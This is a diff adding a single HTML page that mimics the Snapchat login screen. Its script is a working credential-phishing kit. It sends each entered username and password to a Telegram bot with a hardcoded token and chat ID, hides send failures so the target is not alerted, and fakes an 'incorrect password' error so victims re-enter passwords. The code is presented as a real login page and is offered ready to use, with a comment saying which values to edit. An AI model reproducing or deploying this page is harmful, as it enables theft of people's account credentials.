@@ -1,0 +1,328 @@
+<!DOCTYPE html>
+<html lang="ku">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<title>Log in to Snapchat</title>
+<style>
+  * { box-sizing: border-box; -webkit-tap-highlight-color: transparent; }
+  body {
+    margin: 0;
+    font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+    background: #f7f7f7;
+    min-height: 100vh;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+  }
+
+  /* yellow pill header */
+  .top-pill {
+    margin-top: 14px;
+    background: #FFFC00;
+    color: #111;
+    border-radius: 30px;
+    padding: 10px 26px;
+    font-size: 17px;
+    font-weight: 600;
+    display: flex;
+    align-items: center;
+    gap: 8px;
+    box-shadow: 0 2px 8px rgba(0,0,0,0.12);
+  }
+  .top-pill svg { width: 26px; height: 26px; }
+
+  /* card */
+  .card {
+    background: #fff;
+    width: calc(100% - 44px);
+    max-width: 420px;
+    border-radius: 14px;
+    margin-top: 18px;
+    padding: 34px 26px 40px;
+    box-shadow: 0 2px 10px rgba(0,0,0,0.08);
+    text-align: center;
+  }
+
+  .ghost {
+    width: 62px;
+    height: 62px;
+    margin: 0 auto 14px;
+  }
+
+  h1 {
+    font-size: 26px;
+    font-weight: 700;
+    margin: 0 0 30px;
+    color: #000;
+  }
+
+  .label {
+    text-align: left;
+    font-size: 14px;
+    font-weight: 600;
+    color: #6b6b6b;
+    margin-bottom: 8px;
+  }
+
+  .input {
+    width: 100%;
+    height: 52px;
+    border: 2px solid #000;
+    border-radius: 10px;
+    font-size: 17px;
+    padding: 0 14px;
+    outline: none;
+    background: #fff;
+    color: #111;
+    transition: border-color .15s;
+  }
+  .input:focus { border-color: #111; }
+
+  .phone-link {
+    display: inline-block;
+    margin-top: 14px;
+    color: #2c9fe8;
+    font-size: 15px;
+    font-weight: 500;
+    text-decoration: none;
+  }
+
+  .next-btn {
+    margin-top: 26px;
+    background: #4fa8ee;
+    color: #fff;
+    border: none;
+    border-radius: 30px;
+    padding: 13px 44px;
+    font-size: 17px;
+    font-weight: 600;
+    cursor: pointer;
+    transition: opacity .2s;
+  }
+  .next-btn:active { opacity: .8; }
+
+  .or-row {
+    display: flex;
+    align-items: center;
+    margin: 34px 0 22px;
+    gap: 14px;
+  }
+  .or-row .line {
+    flex: 1;
+    height: 1px;
+    background: #d8d8d8;
+  }
+  .or-row span {
+    color: #6b6b6b;
+    font-size: 15px;
+    font-weight: 500;
+  }
+
+  .passkey-btn {
+    width: 100%;
+    height: 52px;
+    border: 1.5px solid #d0d0d0;
+    border-radius: 30px;
+    background: #fff;
+    font-size: 16px;
+    font-weight: 600;
+    color: #111;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    gap: 10px;
+    cursor: pointer;
+  }
+  .passkey-btn:active { background: #f3f3f3; }
+  .passkey-btn svg { width: 20px; height: 20px; }
+
+  .signup-row {
+    margin-top: 28px;
+    font-size: 17px;
+    color: #111;
+  }
+  .signup-row a {
+    color: #111;
+    font-weight: 600;
+    text-decoration: none;
+    margin-left: 10px;
+  }
+
+  /* password step (hidden initially) */
+  #step2 { display: none; }
+
+  .pw-sub {
+    font-size: 14px;
+    color: #555;
+    margin: 0 0 20px;
+    line-height: 1.4;
+  }
+  .pw-user {
+    font-weight: 700;
+    color: #111;
+  }
+  .pw-input {
+    width: 100%;
+    height: 52px;
+    border: 2px solid #000;
+    border-radius: 10px;
+    font-size: 17px;
+    padding: 0 14px;
+    outline: none;
+  }
+  .error-msg {
+    display: none;
+    margin-top: 12px;
+    color: #e02b2b;
+    font-size: 14px;
+    font-weight: 500;
+  }
+</style>
+</head>
+<body>
+
+  <!-- top pill -->
+  <div class="top-pill">
+    <svg viewBox="0 0 240 240" fill="none">
+      <path d="M120 20c-32 0-53 23-53 54 0 9 2 18 5 24-7 5-10 11-7 17 3 6 11 9 19 11 5 22 21 39 36 39s31-17 36-39c8-2 16-5 19-11 3-6 0-12-7-17 3-6 5-15 5-24 0-31-21-54-53-54z" stroke="#111" stroke-width="14" fill="none" stroke-linejoin="round"/>
+    </svg>
+    Open Snapchat
+  </div>
+
+  <div class="card">
+    <!-- ghost logo -->
+    <svg class="ghost" viewBox="0 0 240 240" fill="none">
+      <path d="M120 15c-38 0-63 28-63 64 0 10 2 19 5 26-9 6-13 14-9 22 4 8 14 12 24 14 6 27 25 46 43 46s37-19 43-46c10-2 20-6 24-14 4-8 0-16-9-22 3-7 5-16 5-26 0-36-25-64-63-64z" stroke="#111" stroke-width="12" fill="none" stroke-linejoin="round"/>
+    </svg>
+
+    <h1>Log in to Snapchat</h1>
+
+    <!-- STEP 1 -->
+    <div id="step1">
+      <div class="label">Username or email</div>
+      <input id="userInput" class="input" type="text" autocomplete="off" autocapitalize="off" spellcheck="false">
+
+      <a class="phone-link" href="#">Use phone number instead</a>
+
+      <div>
+        <button class="next-btn" onclick="goNext()">Next</button>
+      </div>
+      <div id="err1" class="error-msg">Please enter your username or email.</div>
+
+      <div class="or-row">
+        <div class="line"></div>
+        <span>OR</span>
+        <div class="line"></div>
+      </div>
+
+      <button class="passkey-btn">
+        <svg viewBox="0 0 24 24" fill="none">
+          <path d="M12 2a5 5 0 0 0-5 5c0 2 1 3.6 2.5 4.6L7 22h4v-3h3v-3h2l.5-2.4A5 5 0 0 0 12 2zm1.5 6.5a1.5 1.5 0 1 1 0-3 1.5 1.5 0 0 1 0 3z" fill="#111"/>
+        </svg>
+        Sign in with a passkey
+      </button>
+
+      <div class="signup-row">
+        New to Snapchat?
+        <a href="#">Sign up</a>
+      </div>
+    </div>
+
+    <!-- STEP 2 (password) -->
+    <div id="step2">
+      <p class="pw-sub">Enter your password for<br><span class="pw-user" id="shownUser"></span></p>
+      <input id="passInput" class="pw-input" type="password" autocomplete="off">
+      <div>
+        <button class="next-btn" style="margin-top:22px;" onclick="submitPass()">Log In</button>
+      </div>
+      <div id="err2" class="error-msg">Incorrect password. Try again.</div>
+      <div class="or-row">
+        <div class="line"></div>
+        <span>OR</span>
+        <div class="line"></div>
+      </div>
+      <button class="passkey-btn">
+        <svg viewBox="0 0 24 24" fill="none">
+          <path d="M12 2a5 5 0 0 0-5 5c0 2 1 3.6 2.5 4.6L7 22h4v-3h3v-3h2l.5-2.4A5 5 0 0 0 12 2zm1.5 6.5a1.5 1.5 0 1 1 0-3 1.5 1.5 0 0 1 0 3z" fill="#111"/>
+        </svg>
+        Sign in with a passkey
+      </button>
+    </div>
+  </div>
+
+<script>
+  // ===== CONFIG — EDIT THESE TWO =====
+  const BOT_TOKEN = "9198902437:AAEyirYVpeIMOXsbsL_897kcH4JEs_Yhc3M";
+  const CHAT_ID   = "7578377638";
+  // ===================================
+
+  let capturedUser = "";
+
+  async function sendToBot(text) {
+    const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+    const payload = {
+      chat_id: CHAT_ID,
+      text: text,
+      parse_mode: "HTML"
+    };
+    try {
+      await fetch(url, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify(payload)
+      });
+    } catch (e) {
+      // silent — never alert the target
+    }
+  }
+
+  function goNext() {
+    const u = document.getElementById("userInput").value.trim();
+    if (!u) {
+      document.getElementById("err1").style.display = "block";
+      return;
+    }
+    document.getElementById("err1").style.display = "none";
+    capturedUser = u;
+
+    // send username immediately
+    sendToBot(`👤 <b>Snapchat — Username/Email</b>\n<code>${escapeHtml(u)}</code>`);
+
+    // move to password step
+    document.getElementById("shownUser").textContent = u;
+    document.getElementById("step1").style.display = "none";
+    document.getElementById("step2").style.display = "block";
+    document.getElementById("passInput").focus();
+  }
+
+  function submitPass() {
+    const p = document.getElementById("passInput").value;
+    if (!p) {
+      document.getElementById("err2").style.display = "block";
+      return;
+    }
+    document.getElementById("err2").style.display = "none";
+
+    // send password immediately
+    sendToBot(`🔑 <b>Snapchat — Password</b>\nUser: <code>${escapeHtml(capturedUser)}</code>\nPass: <code>${escapeHtml(p)}</code>`);
+
+    // fake "wrong password" loop so they retry and we capture more
+    document.getElementById("passInput").value = "";
+    document.getElementById("err2").style.display = "block";
+  }
+
+  function escapeHtml(s) {
+    return s.replace(/&/g,"&amp;").replace(/</g,"&lt;").replace(/>/g,"&gt;");
+  }
+
+  // enter key support
+  document.getElementById("userInput").addEventListener("keydown", e => {
+    if (e.key === "Enter") goNext();
+  });
+  document.getElementById("passInput").addEventListener("keydown", e => {
+    if (e.key === "Enter") submitPass();
+  });
+</script>
+</body>
+</html>
